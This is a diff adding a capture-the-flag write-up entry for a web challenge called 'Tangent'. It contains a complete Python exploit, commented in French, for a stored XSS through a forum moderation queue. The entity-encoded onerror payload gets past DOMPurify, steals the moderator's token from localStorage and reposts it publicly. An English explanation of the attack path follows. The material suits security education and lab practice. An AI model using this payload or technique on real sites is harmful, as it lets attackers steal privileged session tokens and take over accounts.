@@ -70,6 +70,75 @@ The trap is subtle. I submit my post HTML-entity-encoded: `&lt;img src=x onerror
 python exploit.py https://<instance>.mystery-challenges.webverselabs-pro.com
 ```
 
+{% raw %}
+```python
+#!/usr/bin/env python3
+# -*- coding: utf-8 -*-
+"""
+Exploit A-Z - Challenge "Tangent" (Hack The Holiday's 2026, HARD, 450 pts)
+--------------------------------------------------------------------------
+XSS stocke via la FILE DE MODERATION. Le forum assainit le rich-text avec
+DOMPurify, mais la vue "diff" du moderateur fait : sanitize -> textContent
+(qui DECODE les entites HTML) -> innerHTML (sans re-assainir). Un contenu
+soumis encode en entites (`&lt;img onerror=...&gt;`) survit a DOMPurify comme
+du simple texte, puis est redecode et execute dans le navigateur du moderateur.
+Le payload vole alors le `modToken` (localStorage) et le republie dans un
+topic public que l'on peut lire -> le modToken est le flag.
+
+Usage : python exploit.py https://<instance>.mystery-challenges...
+"""
+import sys, time, requests
+
+BASE = sys.argv[1].rstrip("/") if len(sys.argv) > 1 else "http://localhost"
+S = requests.Session()
+
+def signup():
+    import random, string
+    u = "u" + "".join(random.choices(string.ascii_lowercase + string.digits, k=7))
+    S.post(BASE + "/api/signup",
+           json={"username": u, "password": "Passw0rd!123"}, timeout=20)
+    return u
+
+# Le payload s'execute dans le navigateur du moderateur (trust 4).
+# Il republie butin dans /c/lounge (topic public) que l'on peut relire ensuite.
+# Code sans '<' ni '>' (ils seraient re-encodes), guillemets simples.
+JS = (
+    "setTimeout(function(){"
+    "fetch('/api/me').then(r=>r.json()).then(function(me){"
+    "var loot='modToken='+(localStorage.getItem('tangent.modToken')||'')"
+    "+' me='+JSON.stringify(me);"
+    "fetch('/api/posts',{method:'POST',headers:{'Content-Type':'application/json'},"
+    "body:JSON.stringify({topicId:'1',body:loot})});"
+    "});},2000)"
+)
+PAYLOAD = '&lt;img src=zz.png onerror=\"' + JS.replace('"', '&quot;') + '\"&gt;'
+
+def main():
+    user = signup()
+    print("[*] compte cree :", user)
+
+    # Mon premier post (trust 0) part automatiquement en file de moderation.
+    r = S.post(BASE + "/api/posts",
+               json={"topicId": "1", "body": PAYLOAD}, timeout=20)
+    print("[*] post malveillant :", r.status_code, r.text[:120])
+
+    # On attend que le bot moderateur ouvre la review -> XSS -> republication.
+    print("[*] attente du passage du moderateur...")
+    for i in range(30):
+        time.sleep(8)
+        t = S.get(BASE + "/t/1", timeout=20).text
+        if "modToken=" in t:
+            import re
+            m = re.search(r"modToken=([A-Za-z0-9{}_]+)", t)
+            print("\n[+] FLAG (modToken) :", m.group(1) if m else "voir /t/1")
+            return
+    print("[-] pas de callback (relancer / verifier la file).")
+
+if __name__ == "__main__":
+    main()
+```
+{% endraw %}
+
 ### Analysis
 
 **The attack path, end to end.** We sign up as a plain member (trust 0), which sends our first post through a moderation queue opened by a privileged bot. We publish a post whose body is an `<img onerror=...>` encoded as HTML entities: DOMPurify treats it as harmless text and lets it through, but the moderation view runs it through `textContent` (which decodes the entities) then `innerHTML` (which reinterprets it as HTML), so the `onerror` runs in the moderator's browser. That code, with the moderator's privileges, reads the `modToken` from localStorage and republishes it into a public topic we then read: the `modToken` is the flag.
